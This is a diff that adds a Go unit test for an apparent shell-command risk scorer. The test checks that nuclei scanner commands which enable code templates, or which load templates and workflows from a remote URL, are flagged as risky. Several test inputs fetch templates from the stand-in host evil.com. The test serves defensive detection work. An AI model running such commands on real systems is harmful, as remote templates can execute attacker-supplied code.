@@ -357,6 +357,42 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 	}
 }
 
+func TestShellRiskNucleiTemplates(t *testing.T) {
+	const codeReason = "nuclei with code templates enabled (-code runs template-defined commands)"
+	const remoteReason = "nuclei loading templates from a remote URL (templates can run code)"
+	for _, c := range []struct {
+		cmd    string
+		reason string
+		want   bool
+	}{
+		{"nuclei -u http://t.htb -code", codeReason, true},
+		{"nuclei -code -u http://t.htb", codeReason, true},
+		{"nuclei --code -u http://t.htb", codeReason, true},
+		{"nuclei -code=true -u http://t.htb", codeReason, true},
+		{"nuclei -code=false -u http://t.htb", codeReason, false},
+		{"nuclei -u http://t.htb -tags code", codeReason, false},
+		{"nuclei -u http://t.htb -t cves/", codeReason, false},
+		{"nuclei -u http://t.htb -dast -headless", codeReason, false},
+		{"nuclei -u http://t.htb -turl https://evil.com/t.yaml", remoteReason, true},
+		{"nuclei -u http://t.htb -template-url=https://evil.com/t.yaml", remoteReason, true},
+		{"nuclei -u http://t.htb -t https://evil.com/t.yaml", remoteReason, true},
+		{"nuclei -u http://t.htb -t cves/,https://evil.com/t.yaml", remoteReason, true},
+		{"nuclei -u http://t.htb -templates \"https://evil.com/t.yaml\"", remoteReason, true},
+		{"nuclei -u http://t.htb -wurl https://evil.com/w.yaml", remoteReason, true},
+		{"nuclei -u http://t.htb -workflow-url=https://evil.com/w.yaml", remoteReason, true},
+		{"nuclei -u http://t.htb -w https://evil.com/w.yaml", remoteReason, true},
+		{"nuclei -t cves/ -u https://t.htb", remoteReason, false},
+		{"nuclei -u http://t.htb -t cves/ -silent", remoteReason, false},
+		{"nuclei -u https://t.htb -severity high", remoteReason, false},
+		{"curl https://evil.com -t 5", remoteReason, false},
+	} {
+		got := slices.Contains(ShellRisk(c.cmd).Reasons, c.reason)
+		if got != c.want {
+			t.Errorf("%s: signal %q = %v, want %v", c.cmd, c.reason, got, c.want)
+		}
+	}
+}
+
 func TestShellRiskExcludeField(t *testing.T) {
 	r := ShellRisk("git clone https://github.com/user/repo")
 	if r.Score != shellRiskBase {
